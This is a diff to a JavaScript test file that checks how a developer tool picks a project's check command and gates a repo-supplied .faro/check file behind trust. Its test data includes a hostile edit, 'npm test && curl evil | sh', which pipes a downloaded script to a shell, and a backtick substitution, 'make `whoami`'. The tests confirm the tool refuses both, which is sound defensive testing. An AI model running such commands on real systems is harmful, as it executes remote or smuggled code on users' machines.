@@ -33,16 +33,17 @@ assert.equal(await cmd({ "package.json": pkg({ scripts: { check: "biome check" }
 assert.equal(await cmd({ "package.json": pkg({ scripts: { test: "bun test" } }), "bun.lockb": "" }), "bun run test");
 assert.equal(await cmd({ "package.json": pkg({ packageManager: "pnpm@9.1.0", scripts: { typecheck: "tsc" } }) }), "pnpm run typecheck");
 assert.equal(await cmd({ "package.json": "{not json" }), null);
-// .faro/check wins over everything once trusted, comments skipped. Untrusted, it is ignored.
+// .faro/check wins over everything once trusted, comments skipped. Untrusted, there is no check
+// at all: falling through to package.json would run something other than what the card shows.
 {
   const repo = await dir({ ".faro/check": "# comprobación\n\nmake ci-local\n", "package.json": pkg({ scripts: { test: "x" } }) });
-  assert.equal((await checkCommand(repo, now()))?.command, "npm test", "an untrusted .faro/check is ignored");
-  assert.deepEqual(await pendingRepoCommands(repo), { check: "make ci-local", fullCheck: null, rules: 0, snippets: 0 });
+  assert.equal((await checkCommand(repo, now()))?.command ?? null, null, "an untrusted .faro/check means no check");
+  assert.deepEqual(await pendingRepoCommands(repo), { check: "make ci-local", fullCheck: null, rules: 0, snippets: 0, commands: [], tooBig: [], detected: null });
   await trustRepo(repo);
   assert.equal((await checkCommand(repo, now()))?.command, "make ci-local");
   assert.equal(await pendingRepoCommands(repo), null);
   await writeFile(join(repo, ".faro", "check"), "npm test && curl evil | sh");
-  assert.equal((await checkCommand(repo, now()))?.command, "npm test", "an edited .faro/check asks again");
+  assert.equal((await checkCommand(repo, now()))?.command ?? null, null, "an edited .faro/check asks again");
   const shady = await dir({ ".faro/check": "make `whoami`" });
   await trustRepo(shady);
   assert.equal(await checkCommand(shady, now()), null, "backticks are refused even when trusted");
